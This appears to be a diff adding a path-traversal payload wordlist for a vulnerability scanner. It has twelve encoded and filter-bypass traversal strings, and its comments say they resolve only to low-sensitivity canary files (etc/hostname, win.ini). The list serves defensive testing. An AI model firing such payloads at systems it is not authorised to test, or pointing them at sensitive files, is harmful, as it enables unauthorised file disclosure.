@@ -1,0 +1,14 @@
+# Core canaries remain first for fast corroboration; all templates resolve ONLY to low-sensitivity OS canaries.
+# Allowed placeholders: {{UNIX_CANARY}} => etc/hostname; {{WINDOWS_CANARY}} => Windows/win.ini
+../../../../../../{{UNIX_CANARY}}
+..%2f..%2f..%2f..%2f..%2f..%2f{{UNIX_CANARY}}
+..\..\..\..\{{WINDOWS_CANARY}}
+..%5c..%5c..%5cWindows%5c{{WINDOWS_CANARY}}
+%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f{{UNIX_CANARY}}
+..%252f..%252f..%252f..%252f..%252f{{UNIX_CANARY}}
+....//....//....//....//{{UNIX_CANARY}}
+..;/..;/..;/..;/{{UNIX_CANARY}}
+..%255c..%255c..%255c..%255c{{WINDOWS_CANARY}}
+..%2f..%2f..%2f..%2f{{WINDOWS_CANARY}}
+..\../..\../..\../{{WINDOWS_CANARY}}
+%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c{{WINDOWS_CANARY}}
